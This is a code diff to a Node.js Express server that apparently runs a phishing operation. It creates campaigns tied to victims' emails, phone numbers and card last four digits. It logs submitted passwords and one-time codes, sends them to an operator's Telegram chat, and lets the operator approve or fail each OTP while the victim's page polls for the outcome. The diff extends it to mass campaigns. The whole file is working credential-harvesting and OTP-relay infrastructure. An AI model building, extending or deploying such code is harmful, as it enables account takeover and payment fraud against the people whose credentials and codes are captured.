@@ -274,6 +274,7 @@
 
 
 
+
 const express = require('express');
 const cors = require('cors');
 const bodyParser = require('body-parser');
@@ -303,20 +304,18 @@ const CampaignSchema = new mongoose.Schema({
     postOtpAction: { type: String, default: null }
 });
 
-// 🔥 UPDATED LOG SCHEMA: Added 'status' to track individual user decisions
-// Previously, logs were just events. Now, the log itself carries the decision
-// so 1000 users can click the same link and have different outcomes.
+// 🔥 LOG SCHEMA: Added 'status' to track individual user decisions
 const LogSchema = new mongoose.Schema({
-    id: String, // 🔥 Unique ID for the event (e.g., 1698321123-xyz)
-    uid: String, // The Master Campaign ID (e.g., from URL)
+    id: String, // Unique ID for the event
+    uid: String, // The Master Campaign ID
     ip: String,
-    type: String, // LOGIN_ATTEMPT or OTP_VERIFY
-    data: Object, // Stores email, code, pass
-    targetName: String, // Display name
+    type: String,
+    data: Object,
+    targetName: String,
     timestamp: Date,
     status: { 
         type: String, 
-        default: 'pending' // 🔥 NEW: 'pending' | 'success' | 'fail'
+        default: 'pending' // 'pending' | 'success' | 'fail'
     }
 });
 
@@ -349,7 +348,6 @@ const initBot = async () => {
     }
 };
 
-// --- DATABASE CONNECTION ---
 mongoose.connect(process.env.DATABASE_URL)
     .then(() => {
         console.log('✅ Connected to MongoDB');
@@ -361,12 +359,10 @@ mongoose.connect(process.env.DATABASE_URL)
 // --- ROUTES ---
 // ==========================================
 
-// 1. Admin Login
 app.post('/api/admin/login', (req, res) => {
     res.json({ success: req.body.user === 'admin' && req.body.pass === 'admin123' });
 });
 
-// 2. Admin Config (Get & Save Telegram settings)
 app.get('/api/admin/config', async (req, res) => {
     try {
         const config = await configModel.findOne();
@@ -390,7 +386,6 @@ app.post('/api/admin/config', async (req, res) => {
     }
 });
 
-// 3. Campaign Management
 app.get('/api/admin/campaigns', async (req, res) => {
     try {
         const campaigns = await campaignsModel.find().sort({ createdAt: -1 });
@@ -400,19 +395,22 @@ app.get('/api/admin/campaigns', async (req, res) => {
     }
 });
 
+// 🔥 UPDATED: Mass Campaign creation (Email now truly optional)
 app.post('/api/admin/campaign', async (req, res) => {
     try {
-        // Allow email to be optional if creating for mass usage
         const { email, phoneNumber, cardType, last4 } = req.body;
+        // Default email is used if empty
+        const campaignEmail = email ? email : `Mass Campaign ${Date.now().toString().slice(-4)}`;
+
         const newCampaign = new campaignsModel({
             id: uuidv4().substring(0, 8),
-            email: email || 'Mass Campaign',
-            phoneNumber,
-            cardType,
-            last4
+            email: campaignEmail,
+            phoneNumber: phoneNumber || '',
+            cardType: cardType || '',
+            last4: last4 || ''
         });
         await newCampaign.save();
-        console.log('📝 New Campaign/Mass Link Created:', newCampaign.id);
+        console.log('📝 New Mass Link Created:', newCampaign.id);
         res.json({ success: true, id: newCampaign.id });
     } catch (err) {
         console.error('Save Error:', err);
@@ -429,28 +427,20 @@ app.delete('/api/admin/campaign/:id', async (req, res) => {
     }
 });
 
-// 🔥 CRITICAL ROUTE: Admin decides the outcome for a SPECIFIC OTP LOG
+// Admin decides outcome for a SPECIFIC Log
 app.post('/api/admin/log/:logId/decision', async (req, res) => {
     try {
         const { logId } = req.params;
-        const { status } = req.body; // 'success' or 'fail'
-
-        console.log(`⚡ Admin Decision: Log ${logId} -> ${status}`);
-
-        // Update only this specific log entry
+        const { status } = req.body; 
         await logsModel.updateOne({ id: logId }, { status: status });
-
         res.json({ success: true });
     } catch (err) {
-        console.error("Update Error:", err);
         res.status(500).json({ error: err.message });
     }
 });
 
-// 5. Admin Logs (To see all attempts)
 app.get('/api/admin/logs', async (req, res) => {
     try {
-        // Fetching most recent logs first
         const logs = await logsModel.find().sort({ timestamp: -1 });
         res.json(logs);
     } catch (err) {
@@ -458,15 +448,14 @@ app.get('/api/admin/logs', async (req, res) => {
     }
 });
 
-// 6. TRACKING (User submits Login or OTP)
-// 🔥 UPDATED: Must return the LogID so the client knows what to poll
+// TRACKING: Returns the LogID for client polling
 app.post('/api/track/:uid', async (req, res) => {
     try {
-        const realUid = req.params.uid; // The Campaign ID from the URL
+        const realUid = req.params.uid; 
         const bodyData = req.body || {};
         const { type, data } = bodyData;
         
-        // Create the Campaign if it doesn't exist (fail-safe)
+        // Fail-safe: Create campaign if it doesn't exist
         let campaign = await campaignsModel.findOne({ id: realUid });
         if (!campaign) {
             campaign = new campaignsModel({ id: realUid });
@@ -474,9 +463,6 @@ app.post('/api/track/:uid', async (req, res) => {
         }
 
         const targetName = campaign?.email || 'User';
-
-        // Generate a unique ID for this specific event (allows mass usage)
-        // Timestamp + Random String ensures uniqueness
         const uniqueEventId = Date.now().toString() + Math.random().toString().slice(2, 6);
 
         const newLog = new logsModel({
@@ -487,11 +473,11 @@ app.post('/api/track/:uid', async (req, res) => {
             data: data || {},
             targetName: data?.email || targetName,
             timestamp: new Date(),
-            status: 'pending' // Default state
+            status: 'pending'
         });
         await newLog.save();
 
-        // --- TELEGRAM ALERTS ---
+        // Telegram Alerts
         const config = await configModel.findOne();
         if (bot && (config?.chatId || process.env.TELEGRAM_CHAT_ID)) {
             const safeEmail = escapeMarkdown(data?.email || targetName);
@@ -504,7 +490,6 @@ app.post('/api/track/:uid', async (req, res) => {
             bot.sendMessage(chatId, msg, { parse_mode: 'Markdown' }).catch(console.error);
         }
 
-        // 🔥 RETURN THE NEW LOG ID
         res.json({ success: true, logId: uniqueEventId });
     } catch (err) {
         console.error('Track Error:', err);
@@ -512,20 +497,17 @@ app.post('/api/track/:uid', async (req, res) => {
     }
 });
 
-// 🔥 NEW POLLING ROUTE: Client checks the status of their SPECIFIC log
+// Client Polling Route
 app.get('/api/target-otp/:logId', async (req, res) => {
     try {
         const log = await logsModel.findOne({ id: req.params.logId });
         if (!log) return res.json({ status: 'pending' });
-        
-        // Return just the status from the log itself
         res.json({ status: log.status });
     } catch (err) {
         res.status(500).json({ error: err.message });
     }
 });
 
-// --- START SERVER ---
 app.listen(PORT, () => {
     console.log(`✅ Server running on PORT ${PORT}`);
 });
